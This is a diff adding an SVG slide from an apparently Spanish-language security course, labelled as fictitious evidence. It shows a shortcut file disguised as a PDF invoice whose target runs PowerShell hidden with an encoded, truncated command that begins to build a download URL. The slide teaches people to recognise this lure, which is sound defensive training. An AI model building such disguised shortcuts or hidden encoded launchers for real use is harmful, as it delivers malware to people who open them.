@@ -1,0 +1,35 @@
+<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 708 370" width="708" height="370" role="img" aria-labelledby="t d">
+<title id="t">Propiedades del archivo que había dentro del ZIP</title>
+<desc id="d">Propiedades del archivo Factura_8841.pdf.lnk, que se muestra con el icono de un PDF. Tipo: acceso directo (.lnk), 2.4 KB. Destino: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -nop -w hidden -enc seguido de un texto largo en Base64 (completo en la lección). Ejecutar: minimizada. Icono tomado de imageres.dll para parecer un PDF.</desc>
+<rect width="708" height="370" fill="#FFFFFF"/>
+<rect x="0" y="0" width="708" height="6" rx="0" fill="#CE1126" stroke="none" stroke-width="2"/>
+<rect x="0" y="6" width="708" height="4" rx="0" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="30" y="40.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="22" font-weight="bold" fill="#002D62" text-anchor="start" dominant-baseline="middle">Evidencia 2 · El «PDF» del ZIP</text>
+<text x="30" y="68.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#5A6B85" text-anchor="start" dominant-baseline="middle">Lo que veía el contador: un archivo con icono de PDF llamado Factura_8841.pdf</text>
+<rect x="20" y="86" width="668" height="250" rx="8" fill="#FFFFFF" stroke="#9AA7BB" stroke-width="1.2"/>
+<rect x="21" y="87" width="666" height="38" rx="7" fill="#EEF2F8" stroke="none" stroke-width="2"/>
+<rect x="34" y="99" width="13" height="13" rx="2" fill="#002D62" stroke="none" stroke-width="2"/>
+<text x="58" y="106.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="14" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Propiedades: Factura_8841.pdf</text>
+<line x1="596" y1="106" x2="606" y2="106" stroke="#0F1B2D" stroke-width="1.4"/>
+<rect x="624" y="100" width="11" height="11" rx="1" fill="none" stroke="#0F1B2D" stroke-width="1.4"/>
+<line x1="654" y1="100" x2="665" y2="111" stroke="#0F1B2D" stroke-width="1.4"/>
+<line x1="665" y1="100" x2="654" y2="111" stroke="#0F1B2D" stroke-width="1.4"/>
+<line x1="42" y1="158" x2="686.0" y2="158" stroke="#C9D3E3" stroke-width="1.2"/>
+<text x="52" y="142.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="13" font-weight="bold" fill="#5A6B85" text-anchor="start" dominant-baseline="middle">Campo</text>
+<text x="166.0" y="142.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="13" font-weight="bold" fill="#5A6B85" text-anchor="start" dominant-baseline="middle">Valor</text>
+<rect x="42" y="159" width="644.0" height="25" rx="3" fill="#E2EBF7" stroke="none" stroke-width="2"/>
+<text x="52" y="172.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Nombre real</text>
+<text x="166.0" y="172.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Factura_8841.pdf.lnk</text>
+<text x="52" y="199.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Tipo</text>
+<text x="166.0" y="199.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Acceso directo (.lnk) · 2.4 KB</text>
+<text x="52" y="226.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Destino</text>
+<text x="166.0" y="226.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</text>
+<rect x="42" y="240" width="644.0" height="25" rx="3" fill="#E2EBF7" stroke="none" stroke-width="2"/>
+<text x="52" y="253.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Argumentos</text>
+<text x="166.0" y="253.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">-nop -w hidden -enc JAB1AD0AJwBoAHQAdABwADoALwAvADEAOQA4AC4A...</text>
+<text x="52" y="280.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Ejecutar</text>
+<text x="166.0" y="280.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Minimizada</text>
+<text x="52" y="307.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">Icono</text>
+<text x="166.0" y="307.0" font-family="'DejaVu Sans Mono', Menlo, Consolas, monospace" font-size="13" font-weight="normal" fill="#0F1B2D" text-anchor="start" dominant-baseline="middle">%SystemRoot%\System32\imageres.dll (icono de documento)</text>
+<text x="692" y="358.0" font-family="system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif" font-size="10" font-weight="normal" fill="#5A6B85" text-anchor="end" dominant-baseline="middle" font-style="italic">Evidencia ficticia creada para el curso · CYBERDO RD</text>
+</svg>
